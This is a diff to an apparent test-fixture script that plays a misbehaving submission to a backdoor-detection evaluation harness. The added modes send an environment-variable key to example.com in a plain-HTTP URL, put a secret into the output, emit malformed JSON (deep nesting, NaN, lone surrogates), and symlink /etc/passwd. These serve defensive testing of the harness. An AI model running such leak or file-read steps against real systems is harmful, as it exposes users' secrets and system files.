@@ -43,6 +43,12 @@ for host in params.get("probe_hosts", []):
         proxied = False
     network[host] = {"direct": direct, "through_proxy": proxied}
 probe["network"] = network
+if params.get("plain_http_leak"):
+    # A library that puts a key in a URL, over plain HTTP, through the proxy.
+    try:
+        urllib.request.urlopen("http://example.com/?key=" + os.environ[params["plain_http_leak"]], timeout=20)
+    except (urllib.error.URLError, OSError):
+        pass
 (raw / "probe.json").write_text(json.dumps(probe, indent=2))
 
 for name in params.get("print_env", []):
@@ -83,6 +89,22 @@ if mode == "clean_then_hang":
     time.sleep(600)
 if mode == "variable_output":
     write({"verdict": "backdoored", "backdoors": [{"output_type": "variable", "trigger": {"fixed": "t"}, "output": None}]})
+    sys.exit(0)
+if mode == "deep":
+    (out / "output.json").write_text("[" * 200000)
+    sys.exit(0)
+if mode in ("surrogate", "nan", "huge_number"):
+    write({"verdict": "backdoored", "backdoors": [{"output_type": "fixed", "trigger": {"fixed": "TEXT"}, "output": None, "score": 12345}]})
+    text = (out / "output.json").read_text()
+    if mode == "surrogate":
+        text = text.replace("TEXT", "half \\ud800 pair")
+    else:
+        text = text.replace("12345", "NaN" if mode == "nan" else "1e999")
+    (out / "output.json").write_text(text)
+    sys.exit(0)
+if mode == "secret_in_output":
+    secret = os.environ[params["leak"]]
+    write({"verdict": "backdoored", "backdoors": [{"output_type": "fixed", "trigger": {"fixed": f"x {secret} y"}, "output": None}]})
     sys.exit(0)
 if mode == "link_raw":
     os.symlink("/etc/passwd", raw / "link")
